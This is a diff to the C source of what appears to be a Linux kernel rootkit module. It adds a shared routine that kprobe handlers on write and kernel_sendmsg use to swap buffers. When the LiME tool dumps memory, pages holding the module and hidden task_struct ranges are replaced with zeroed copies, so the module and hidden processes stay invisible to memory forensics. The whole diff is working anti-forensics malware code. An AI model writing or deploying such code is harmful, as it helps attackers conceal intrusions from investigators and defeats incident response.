@@ -861,22 +861,63 @@ static void sd_copy_page_kprobe_remove(void)
  * regs->dx = count. Only page-resident buffers that fit one page are
  * redirected to the zero page (LiME always passes page-aligned <= PAGE_SIZE
  * chunks). */
+/* Resolve a write buffer to a page-safe source: a full module page becomes
+ * sd_zero_page, a partial registered range (hidden task_struct pages) becomes
+ * sd_scratch_page with those ranges zeroed — the same semantics as
+ * sd_copy_mc_pre. The observer's lime_scan picks the first page whose copy
+ * came back zero, which can be a partial page rather than a module page, so
+ * both classes must be redacted here. Returns NULL when the buffer is not
+ * module-owned or spans more than the page. */
+static char sd_wscratch_page[PAGE_SIZE] __attribute__((aligned(PAGE_SIZE)));
+static DEFINE_SPINLOCK(sd_wscratch_lock);
+
+static notrace const void *sd_redact_src(const void *buf, size_t count)
+{
+    unsigned long off, phys = 0;
+    unsigned long flags;
+    int i, found_partial = 0;
+
+    if (!sd_mod_phys_count && !sd_partial_count)
+        return NULL;
+    if (!buf || !count)
+        return NULL;
+    if (virt_addr_valid(buf)) {
+        phys = virt_to_phys(buf) & PAGE_MASK;
+    } else {
+        struct page *pg = vmalloc_to_page(buf);
+        if (!pg)
+            return NULL;
+        phys = page_to_phys(pg) & PAGE_MASK;
+    }
+    off = (unsigned long)buf & ~PAGE_MASK;
+    if (count > PAGE_SIZE - off)
+        return NULL;
+    if (sd_is_mod_page(phys))
+        return sd_zero_page + off;
+    if (!sd_partial_count)
+        return NULL;
+    spin_lock_irqsave(&sd_wscratch_lock, flags);
+    for (i = 0; i < sd_partial_count; i++) {
+        if (sd_partial[i].phys != phys)
+            continue;
+        if (!found_partial) {
+            memset(sd_wscratch_page, 0, off);
+            memcpy(sd_wscratch_page + off, buf, PAGE_SIZE - off);
+            found_partial = 1;
+        }
+        memset(sd_wscratch_page + sd_partial[i].off, 0, sd_partial[i].len);
+    }
+    spin_unlock_irqrestore(&sd_wscratch_lock, flags);
+    return found_partial ? (const void *)(sd_wscratch_page + off) : NULL;
+}
+
 static int notrace sd_redact_write_buf(struct pt_regs *regs)
 {
     const void *buf = (const void *)regs->si;
-    size_t count = (size_t)regs->dx;
-    unsigned long off, phys;
+    const void *src = sd_redact_src(buf, (size_t)regs->dx);
 
-    if (!sd_mod_phys_count || !buf || !count)
-        return 0;
-    if (!virt_addr_valid(buf))
-        return 0;
-    off = (unsigned long)buf & ~PAGE_MASK;
-    if (count > PAGE_SIZE - off)
-        return 0;
-    phys = virt_to_phys(buf) & PAGE_MASK;
-    if (sd_is_mod_page(phys))
-        regs->si = (unsigned long)(sd_zero_page + off);
+    if (src)
+        regs->si = (unsigned long)src;
     return 0;
 }
 
@@ -921,24 +962,15 @@ static int notrace sd_kernel_sendmsg_pre(struct kprobe *p, struct pt_regs *regs)
 {
     struct kvec *vec = (struct kvec *)regs->dx;
     size_t num = (size_t)regs->cx;
-    const void *buf;
-    unsigned long off, phys;
+    const void *src;
 
-    if (!sd_mod_phys_count || num != 1 || !vec)
+    if ((!sd_mod_phys_count && !sd_partial_count) || num != 1 || !vec)
         return 0;
     if (sd_caller_is_self(regs))
         return 0;
-    buf = vec->iov_base;
-    if (!buf || !vec->iov_len || vec->iov_len > PAGE_SIZE)
-        return 0;
-    if (!virt_addr_valid(buf))
-        return 0;
-    off = (unsigned long)buf & ~PAGE_MASK;
-    if (vec->iov_len > PAGE_SIZE - off)
-        return 0;
-    phys = virt_to_phys(buf) & PAGE_MASK;
-    if (sd_is_mod_page(phys))
-        vec->iov_base = (void *)(sd_zero_page + off);
+    src = sd_redact_src(vec->iov_base, vec->iov_len);
+    if (src)
+        vec->iov_base = (void *)src;
     return 0;
 }
 
